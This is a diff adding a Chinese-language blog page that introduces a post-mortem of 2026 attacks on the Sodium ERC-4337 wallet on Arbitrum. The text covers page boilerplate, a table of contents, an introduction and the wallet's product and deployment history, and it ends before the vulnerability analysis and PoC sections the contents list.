@@ -1,0 +1,1085 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#222"><meta name="generator" content="Hexo 8.1.2">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/apple-touch-icon-next.png">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon-32x32-next.png">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon-16x16-next.png">
+  <link rel="mask-icon" href="/images/logo.svg" color="#222">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.3.1/css/all.min.css" integrity="sha256-4Lad8m4ZWW1Lgb9+sMVLYEfnIh7BjV1NQMEe79Pviks=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.1.1/animate.min.css" integrity="sha256-PR7ttpcvz8qrF57fur/yAx1qXMFJeJFiA6pSzWi0OIE=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"caocongyu.github.io","root":"/","images":"/images","scheme":"Pisces","darkmode":false,"version":"8.29.1","exturl":false,"sidebar":{"position":"left","width_expanded":320,"width_dual_column":240,"display":"always","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"default","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":false,"style":null},"fold":{"enable":false,"height":500},"language":false},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"pangu":false,"comments":{"style":"tabs","active":null,"storage":true,"lazyload":false,"nav":null},"stickytabs":false,"motion":{"enable":true,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="1. 引言过去几年，账户抽象（Account Abstraction，ERC-4337）被寄予厚望：去掉私钥、用 MPC、ZK 或生物识别做“更好的钱包”，让普通用户不用再担心助记词丢失。但账户抽象也带来了一个经常被低估的攻击面——验证阶段本身。ERC-4337 允许每个钱包自行判断“这笔操作到底该不该被信任”，即 validateUserOp 的逻辑由钱包自己定义；ERC-4337 本身不关心验">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Sodium 全景复盘：一个 ERC-4337 智能合约钱包是如何在验证阶段失守被连续攻击的">
+<meta property="og:url" content="https://caocongyu.github.io/sodium-erc4337-verification-bypass/index.html">
+<meta property="og:site_name" content="Cao Congyu">
+<meta property="og:description" content="1. 引言过去几年，账户抽象（Account Abstraction，ERC-4337）被寄予厚望：去掉私钥、用 MPC、ZK 或生物识别做“更好的钱包”，让普通用户不用再担心助记词丢失。但账户抽象也带来了一个经常被低估的攻击面——验证阶段本身。ERC-4337 允许每个钱包自行判断“这笔操作到底该不该被信任”，即 validateUserOp 的逻辑由钱包自己定义；ERC-4337 本身不关心验">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://caocongyu.github.io/lab/sodium-erc4337/picture/3.1-%E6%AD%A3%E5%B8%B8%E6%B5%81%E7%A8%8B-%E9%AA%8C%E8%AF%81-%E6%89%A7%E8%A1%8C.png">
+<meta property="og:image" content="https://caocongyu.github.io/lab/sodium-erc4337/picture/3.1.2.png">
+<meta property="og:image" content="https://caocongyu.github.io/lab/sodium-erc4337/picture/3.2-%E5%85%B3%E9%94%AE%E4%BB%A3%E7%A0%81.png">
+<meta property="og:image" content="https://caocongyu.github.io/lab/sodium-erc4337/picture/3.2.1.png">
+<meta property="og:image" content="https://caocongyu.github.io/lab/sodium-erc4337/picture/3.2.2.png">
+<meta property="og:image" content="https://caocongyu.github.io/lab/sodium-erc4337/picture/3.2.3.png">
+<meta property="og:image" content="https://caocongyu.github.io/lab/sodium-erc4337/picture/3.2.4.png">
+<meta property="og:image" content="https://caocongyu.github.io/lab/sodium-erc4337/picture/5.1.png">
+<meta property="og:image" content="https://caocongyu.github.io/lab/sodium-erc4337/picture/5.2.png">
+<meta property="og:image" content="https://caocongyu.github.io/lab/sodium-erc4337/picture/5.2.1.png">
+<meta property="og:image" content="https://caocongyu.github.io/lab/sodium-erc4337/picture/5.2.2.png">
+<meta property="og:image" content="https://caocongyu.github.io/lab/sodium-erc4337/picture/5.3.png">
+<meta property="article:published_time" content="2026-12-02T15:34:00.000Z">
+<meta property="article:modified_time" content="2026-12-02T15:37:19.721Z">
+<meta property="article:author" content="Cao Congyu">
+<meta property="article:tag" content="ERC-4337">
+<meta property="article:tag" content="智能合约钱包">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://caocongyu.github.io/lab/sodium-erc4337/picture/3.1-%E6%AD%A3%E5%B8%B8%E6%B5%81%E7%A8%8B-%E9%AA%8C%E8%AF%81-%E6%89%A7%E8%A1%8C.png">
+
+
+<link rel="canonical" href="https://caocongyu.github.io/sodium-erc4337-verification-bypass/">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://caocongyu.github.io/sodium-erc4337-verification-bypass/","path":"/sodium-erc4337-verification-bypass/","title":"Sodium 全景复盘：一个 ERC-4337 智能合约钱包是如何在验证阶段失守被连续攻击的"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>Sodium 全景复盘：一个 ERC-4337 智能合约钱包是如何在验证阶段失守被连续攻击的 | Cao Congyu</title>
+  
+
+
+
+
+
+
+
+
+  
+<script src="/js/utils.js" defer></script><script src="/js/motion.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+
+
+
+  
+
+
+
+
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage" class="use-motion">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-search popup-trigger" aria-label="搜索" role="button">
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">Cao Congyu</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">中国海洋大学 · 青岛</p>
+  </div>
+
+  <div class="site-nav-toggle" aria-label="切换导航栏" role="button">
+      <i class="fa fa-ellipsis fa-fw fa-lg"></i>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section"><i class="fa fa-home fa-fw"></i>首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section"><i class="fa fa-archive fa-fw"></i>归档</a></li><li class="menu-item menu-item-截稿追踪"><a href="https://caocongyu.github.io/conf-deadlines/" rel="section"><i class="fa fa-calendar fa-fw"></i>截稿追踪</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#1-%E5%BC%95%E8%A8%80"><span class="nav-number">1.</span> <span class="nav-text">1. 引言</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#2-%E8%83%8C%E6%99%AF%EF%BC%9AERC-4337-%E4%B8%8E-Sodium"><span class="nav-number">2.</span> <span class="nav-text">2. 背景：ERC-4337 与 Sodium</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#2-1-Sodium-%E7%9A%84%E5%89%8D%E4%B8%96%E4%BB%8A%E7%94%9F"><span class="nav-number">2.1.</span> <span class="nav-text">2.1 Sodium 的前世今生</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#2-2-UserOperation"><span class="nav-number">2.2.</span> <span class="nav-text">2.2 UserOperation</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#2-3-Bundler"><span class="nav-number">2.3.</span> <span class="nav-text">2.3 Bundler</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#2-4-EntryPoint-%E4%B8%8E%E9%AA%8C%E8%AF%81%E9%98%B6%E6%AE%B5"><span class="nav-number">2.4.</span> <span class="nav-text">2.4 EntryPoint 与验证阶段</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#2-5-Paymaster"><span class="nav-number">2.5.</span> <span class="nav-text">2.5 Paymaster</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#2-6-Sodium-%E7%9A%84%E7%AD%BE%E5%90%8D%E3%80%81%E4%BC%9A%E8%AF%9D%E5%AF%86%E9%92%A5%E4%B8%8E-authProof"><span class="nav-number">2.6.</span> <span class="nav-text">2.6 Sodium 的签名、会话密钥与 _authProof</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#2-7-MPC-%E7%AD%BE%E5%90%8D%E4%B8%8E%E9%93%BE%E4%B8%8A%E6%8E%88%E6%9D%83%E9%AA%8C%E8%AF%81"><span class="nav-number">2.7.</span> <span class="nav-text">2.7 MPC 签名与链上授权验证</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#3-%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90"><span class="nav-number">3.</span> <span class="nav-text">3. 漏洞分析</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#3-1-%E6%AD%A3%E5%B8%B8%E6%83%85%E5%86%B5%E4%B8%8B%E5%BA%94%E8%AF%A5%E5%8F%91%E7%94%9F%E4%BB%80%E4%B9%88"><span class="nav-number">3.1.</span> <span class="nav-text">3.1 正常情况下应该发生什么</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#3-1-1-UserOperation-%E7%9A%84%E7%94%9F%E5%91%BD%E5%91%A8%E6%9C%9F"><span class="nav-number">3.1.1.</span> <span class="nav-text">3.1.1 UserOperation 的生命周期</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#3-1-2-%E6%96%B0%E5%A2%9E%E4%BC%9A%E8%AF%9D%E5%AF%86%E9%92%A5%E9%9C%80%E8%A6%81%E6%BB%A1%E8%B6%B3%E7%9A%84%E4%B8%A4%E7%B1%BB%E9%AA%8C%E8%AF%81"><span class="nav-number">3.1.2.</span> <span class="nav-text">3.1.2 新增会话密钥需要满足的两类验证</span></a></li></ol></li><li class="nav-item nav-level-3"><a class="nav-link" href="#3-2-%E5%85%B3%E9%94%AE%E4%BB%A3%E7%A0%81"><span class="nav-number">3.2.</span> <span class="nav-text">3.2 关键代码</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#3-2-1-UserOperation-%E9%AA%8C%E8%AF%81%E5%85%A5%E5%8F%A3"><span class="nav-number">3.2.1.</span> <span class="nav-text">3.2.1 UserOperation 验证入口</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#3-2-2-checkValidSodiumSignature%E9%AA%8C%E8%AF%81%E4%BA%86%E4%BB%80%E4%B9%88"><span class="nav-number">3.2.2.</span> <span class="nav-text">3.2.2 checkValidSodiumSignature验证了什么</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#3-2-3-executeWithSodiumAuthSession%E5%88%86%E6%94%AF%E7%9A%84%E9%AA%8C%E8%AF%81%E6%9D%A1%E4%BB%B6"><span class="nav-number">3.2.3.</span> <span class="nav-text">3.2.3 executeWithSodiumAuthSession分支的验证条件</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#3-2-4-authProof%E4%B8%8D%E5%9C%A8-UserOperation-%E9%AA%8C%E8%AF%81%E9%93%BE%E8%B7%AF"><span class="nav-number">3.2.4.</span> <span class="nav-text">3.2.4 _authProof不在 UserOperation 验证链路</span></a></li></ol></li><li class="nav-item nav-level-3"><a class="nav-link" href="#3-3-%E6%BC%8F%E6%B4%9E%E6%A0%B9%E5%9B%A0"><span class="nav-number">3.3.</span> <span class="nav-text">3.3 漏洞根因</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#3-4-%E4%B8%BA%E4%BB%80%E4%B9%88%E6%94%BB%E5%87%BB%E8%80%85%E5%8F%AF%E4%BB%A5%E7%BB%95%E8%BF%87%E6%AD%A3%E5%B8%B8%E6%9D%83%E9%99%90"><span class="nav-number">3.4.</span> <span class="nav-text">3.4 为什么攻击者可以绕过正常权限</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#3-5-%E4%BB%8E%E4%BB%A3%E7%A0%81%E6%BC%8F%E6%B4%9E%E5%88%B0%E5%8F%AF%E5%88%A9%E7%94%A8%E6%9D%A1%E4%BB%B6"><span class="nav-number">3.5.</span> <span class="nav-text">3.5 从代码漏洞到可利用条件</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#4-%E6%9C%AC%E5%9C%B0-fork-PoC-%E5%A4%8D%E7%8E%B0"><span class="nav-number">4.</span> <span class="nav-text">4. 本地 fork PoC 复现</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#4-1-PoC-%E5%A4%8D%E7%8E%B0%E7%9B%AE%E6%A0%87%E4%B8%8E%E7%8E%AF%E5%A2%83"><span class="nav-number">4.1.</span> <span class="nav-text">4.1 PoC 复现目标与环境</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-2-%E6%9E%84%E9%80%A0%E6%81%B6%E6%84%8F-ERC-1271-signer"><span class="nav-number">4.2.</span> <span class="nav-text">4.2 构造恶意 ERC-1271 signer</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-3-%E6%9E%84%E9%80%A0%E6%81%B6%E6%84%8F-UserOperation"><span class="nav-number">4.3.</span> <span class="nav-text">4.3 构造恶意 UserOperation</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-4-%E9%AA%8C%E8%AF%81%E7%BB%95%E8%BF%87%E4%B8%8E-EntryPoint-%E7%BB%93%E7%AE%97"><span class="nav-number">4.4.</span> <span class="nav-text">4.4 验证绕过与 EntryPoint 结算</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-5-PoC-%E5%85%B3%E9%94%AE%E6%96%AD%E8%A8%80%E5%92%8C%E8%BF%90%E8%A1%8C%E7%BB%93%E6%9E%9C"><span class="nav-number">4.5.</span> <span class="nav-text">4.5 PoC 关键断言和运行结果</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-6-%E5%AF%B9%E7%85%A7%E6%B5%8B%E8%AF%95%EF%BC%9A%E6%97%A0%E6%95%88%E7%AD%BE%E5%90%8D%E8%A7%A6%E5%8F%91-AA24"><span class="nav-number">4.6.</span> <span class="nav-text">4.6 对照测试：无效签名触发 AA24</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#5-%E7%9C%9F%E5%AE%9E%E6%94%BB%E5%87%BB%E4%BA%8B%E4%BB%B6"><span class="nav-number">5.</span> <span class="nav-text">5. 真实攻击事件</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#5-1-2026-07-12-gas-%E6%8A%BC%E9%87%91%E6%89%B9%E9%87%8F%E6%B4%97%E5%8A%AB"><span class="nav-number">5.1.</span> <span class="nav-text">5.1 2026-07-12 gas 押金批量洗劫</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#5-1-1-%E6%94%BB%E5%87%BB%E5%89%8D%E6%8F%90"><span class="nav-number">5.1.1.</span> <span class="nav-text">5.1.1 攻击前提</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#5-1-2-%E6%94%BB%E5%87%BB%E5%90%88%E7%BA%A6-A-B"><span class="nav-number">5.1.2.</span> <span class="nav-text">5.1.2 攻击合约 A &#x2F; B</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#5-1-3-%E7%9C%9F%E5%AE%9E-UserOperation-%E6%9E%84%E9%80%A0"><span class="nav-number">5.1.3.</span> <span class="nav-text">5.1.3 真实 UserOperation 构造</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#5-1-4-%E7%AD%BE%E5%90%8D%E4%B8%8E%E9%AA%8C%E8%AF%81%E7%BB%95%E8%BF%87"><span class="nav-number">5.1.4.</span> <span class="nav-text">5.1.4 签名与验证绕过</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#5-1-5-EntryPoint-prefund-%E4%B8%8E-gas-%E7%BB%93%E7%AE%97"><span class="nav-number">5.1.5.</span> <span class="nav-text">5.1.5 EntryPoint prefund 与 gas 结算</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#5-1-6-%E4%B8%9A%E5%8A%A1%E6%89%A7%E8%A1%8C%E5%A4%B1%E8%B4%A5%E4%BD%86%E8%B5%84%E4%BA%A7%E4%BB%8D%E6%B5%81%E5%87%BA"><span class="nav-number">5.1.6.</span> <span class="nav-text">5.1.6 业务执行失败但资产仍流出</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#5-1-7-%E5%AE%8C%E6%95%B4%E9%93%BE%E4%B8%8A%E6%94%BB%E5%87%BB%E9%93%BE"><span class="nav-number">5.1.7.</span> <span class="nav-text">5.1.7 完整链上攻击链</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#5-1-8-%E6%94%BB%E5%87%BB%E8%A7%84%E6%A8%A1%E4%B8%8E%E7%BB%8F%E6%B5%8E%E7%BB%93%E6%9E%9C"><span class="nav-number">5.1.8.</span> <span class="nav-text">5.1.8 攻击规模与经济结果</span></a></li></ol></li><li class="nav-item nav-level-3"><a class="nav-link" href="#5-2-2026-07-13-Lumi-Finance-%E6%97%A0%E9%99%90%E6%8E%88%E6%9D%83%E6%90%AC%E7%A9%BA"><span class="nav-number">5.2.</span> <span class="nav-text">5.2 2026-07-13 Lumi Finance 无限授权搬空</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#5-2-1-%E7%AC%AC%E4%B8%80%E6%AD%A5%EF%BC%9A%E9%AA%8C%E8%AF%81%E9%98%B6%E6%AE%B5%E8%90%BD%E5%9C%B0%E6%97%A0%E9%99%90%E6%8E%88%E6%9D%83"><span class="nav-number">5.2.1.</span> <span class="nav-text">5.2.1 第一步：验证阶段落地无限授权</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#5-2-2-%E7%AC%AC%E4%BA%8C%E6%AD%A5%EF%BC%9A%E7%8B%AC%E7%AB%8B%E4%BA%A4%E6%98%93-transferFrom-%E6%90%AC%E7%A9%BA"><span class="nav-number">5.2.2.</span> <span class="nav-text">5.2.2 第二步：独立交易 transferFrom 搬空</span></a></li></ol></li><li class="nav-item nav-level-3"><a class="nav-link" href="#5-3-%E4%B8%80%E4%B8%AA%E6%9C%88%E7%9A%84%E8%B7%9F%E9%A3%8E%E6%94%BB%E5%87%BB"><span class="nav-number">5.3.</span> <span class="nav-text">5.3 一个月的跟风攻击</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#5-4-%E7%BB%8F%E6%B5%8E%E7%BB%93%E5%B1%80"><span class="nav-number">5.4.</span> <span class="nav-text">5.4 经济结局</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#6-%E4%B8%BA%E4%BB%80%E4%B9%88%E6%BC%8F%E6%B4%9E%E8%87%B3%E4%BB%8A%E6%B2%A1%E6%9C%89%E8%A2%AB%E4%BF%AE%E5%A4%8D"><span class="nav-number">6.</span> <span class="nav-text">6. 为什么漏洞至今没有被修复</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#7-%E5%8F%8D%E6%80%9D"><span class="nav-number">7.</span> <span class="nav-text">7. 反思</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E9%99%84%E5%BD%95%EF%BC%9A%E5%85%B3%E9%94%AE%E9%93%BE%E4%B8%8A-%E4%BB%A3%E7%A0%81%E7%B4%A2%E5%BC%95"><span class="nav-number">8.</span> <span class="nav-text">附录：关键链上&#x2F;代码索引</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E9%93%BE%E4%B8%8A%E5%9C%B0%E5%9D%80%E4%B8%8E%E4%BA%A4%E6%98%93"><span class="nav-number">8.1.</span> <span class="nav-text">链上地址与交易</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%AE%98%E6%96%B9%E9%93%BE%E4%B8%8B%E6%9D%90%E6%96%99"><span class="nav-number">8.2.</span> <span class="nav-text">官方链下材料</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E6%9C%AC%E5%9C%B0%E9%99%84%E4%BB%B6"><span class="nav-number">8.3.</span> <span class="nav-text">本地附件</span></a></li></ol></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="Cao Congyu"
+      src="https://avatars.githubusercontent.com/u/107200322?v=4">
+  <p class="site-author-name" itemprop="name">Cao Congyu</p>
+  <div class="site-description" itemprop="description">Hello ~</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">1</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+        <span class="site-state-item-count">1</span>
+        <span class="site-state-item-name">分类</span>
+      </div>
+      <div class="site-state-item site-state-tags">
+        <span class="site-state-item-count">2</span>
+        <span class="site-state-item-name">标签</span>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/caocongyu" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;caocongyu" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="https://caocongyu.github.io/conf-deadlines/" title="截稿追踪 → https:&#x2F;&#x2F;caocongyu.github.io&#x2F;conf-deadlines&#x2F;" rel="noopener me"><i class="fa fa-calendar fa-fw"></i>截稿追踪</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://caocongyu.github.io/sodium-erc4337-verification-bypass/">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="https://avatars.githubusercontent.com/u/107200322?v=4">
+      <meta itemprop="name" content="Cao Congyu">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="Cao Congyu">
+      <meta itemprop="description" content="Hello ~">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="Sodium 全景复盘：一个 ERC-4337 智能合约钱包是如何在验证阶段失守被连续攻击的 | Cao Congyu">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          Sodium 全景复盘：一个 ERC-4337 智能合约钱包是如何在验证阶段失守被连续攻击的
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+      
+
+      <time title="创建时间：2026-12-02 23:34:00 / 修改时间：23:37:19" itemprop="dateCreated datePublished" datetime="2026-12-02T23:34:00+08:00">2026-12-02</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/%E5%AE%89%E5%85%A8/" itemprop="url" rel="index"><span itemprop="name">安全</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><h2 id="1-引言"><a href="#1-引言" class="headerlink" title="1. 引言"></a>1. 引言</h2><p>过去几年，账户抽象（Account Abstraction，ERC-4337）被寄予厚望：去掉私钥、用 MPC、ZK 或生物识别做“更好的钱包”，让普通用户不用再担心助记词丢失。但账户抽象也带来了一个经常被低估的攻击面——<strong>验证阶段本身</strong>。ERC-4337 允许每个钱包自行判断“这笔操作到底该不该被信任”，即 <code>validateUserOp</code> 的逻辑由钱包自己定义；ERC-4337 本身不关心验证阶段如何实现，只关心返回的验证结果。</p>
+<p>因此如果某个钱包的验证逻辑写错了，ERC-4337 中围绕“先扣费后执行、批准即生效、失败不退款”用于保障 Bundler 利益的经济机制，都会反过来变成攻击。</p>
+<span id="more"></span>
+<p>本文完整复盘 Arbitrum 上的 MPC 智能合约钱包 <strong>Sodium</strong> 在 2026 年 7 月至 8 月发生的一系列真实链上攻击：一次性从 300 个钱包卷走 11.76 ETH 的 gas 押金洗劫，紧接着次日针对 Lumi Finance 用户的无限授权搬空，以及之后持续一个月的“抄作业”式跟风攻击。下文先交代 Sodium 从黑客松到关闭注册的产品史，再说明 ERC-4337 与 Sodium 的认证架构，然后依次拆解代码漏洞、本地 fork PoC 复现和真实事件，最后讨论这一问题对 AA 钱包生态的普遍意义。</p>
+<h2 id="2-背景：ERC-4337-与-Sodium"><a href="#2-背景：ERC-4337-与-Sodium" class="headerlink" title="2. 背景：ERC-4337 与 Sodium"></a>2. 背景：ERC-4337 与 Sodium</h2><h3 id="2-1-Sodium-的前世今生"><a href="#2-1-Sodium-的前世今生" class="headerlink" title="2.1 Sodium 的前世今生"></a>2.1 Sodium 的前世今生</h3><p>Sodium 不是 MetaMask 那种面向所有链上用户的通用钱包。它是香港工作室 <strong>Ticker Logic Co., Ltd.</strong>（对外也称 Ticker Logic Studio）为自己的链游 <strong>Lumiterra</strong> 和链上金融协议 <strong>Lumi Finance</strong> 做的账户抽象钱包：玩家用 Google 或已有的 Web3 钱包登录，不必保管助记词，链上会为每人部署一份智能合约账户。所谓账户抽象，就是把“谁有权动这笔钱”写成合约逻辑，而不是绑死在一把 EOA 私钥上；Sodium 选用的实现标准是 ERC-4337。工作室对外宣传的安全卖点是多方计算（Multi-Party Computation，MPC）：私钥被拆成多份、由多方各自持有，签名时协作产出，完整私钥从不在单点出现。链上真正负责核验这份授权的，是后文会讲到的 <code>SodiumAuth</code> 合约。</p>
+<p>产品出现得比链上合约更早。npm 上的 <code>@0xsodium/wallet-contracts</code> 在 2022 年 11 月 25 日首次发布，<code>@0xsodium/wallet</code> 在同年 12 月 27 日跟上，2023 年 2 月 22 日发到 <code>1.0.0</code>。2023 年 6 月 25 日至 7 月 7 日，Mask Network 等主办的 ETHShanghai 黑客松期间，同一工作室交出了两件配套作品：Developer Tools 赛道第一名是 Sodium Wallet，游戏赛道第一名是 Lumiterra。同年 7 月 12 日，合约包停在 <code>0.0.8-beta</code>；7 月 17 日官方 Medium 把产品定位写成“面向元宇宙的下一代钱包”：ERC-4337、MPC、类似 Web2 的登录、智能合约代管账户。7 月 21 日各媒体盘点获奖名单时，Sodium 已经作为“给 dApp 提供钱包即服务”的项目被公开点名。</p>
+<p>链上开张是同一天完成的。2023 年 10 月 21 日 12:28 UTC，Arbiscan 标记为 <strong>Lumi Finance: Deployer</strong> 的地址 <code>lumiterra.eth</code>（<code>0x0f369f61983cb0c4a432E4A81aAAA24F2D48Be45</code>）连续调用 Safe 团队维护的公共 CREATE2 工厂，把 Sodium 的核心合约部署到 Arbitrum One 的固定地址上：逻辑实现合约（12:28:08）、用户钱包工厂 Factory（12:28:13，<a target="_blank" rel="noopener" href="https://arbiscan.io/address/0x5Eb4bcAEB78a7a765FA3F7285eE6B3E08CCB2c09">0x5Eb4bcAEB78a7a765FA3F7285eE6B3E08CCB2c09</a>）、负责核验 MPC 授权证明的 <code>SodiumAuth</code>（12:28:34，<a target="_blank" rel="noopener" href="https://arbiscan.io/address/0x8987ECEa30337FD2ebC5A07Da0cc6EFFCc051BE6">0x8987ECEa30337FD2ebC5A07Da0cc6EFFCc051BE6</a>）。Factory 的所有权随即转到这个部署者地址。约两个半小时后，第一份用户钱包代理出现在区块 <code>142627831</code>（<a target="_blank" rel="noopener" href="https://arbiscan.io/tx/0x92387e217773ead08382728d709f8359980cdd2bf19aeba7530b32ee33525305">创建交易</a>）。此后所有经官方 SDK 开户的账户都调用这一份 Factory；差异只在每个用户的 salt，因此地址各不相同，模具只有一个。</p>
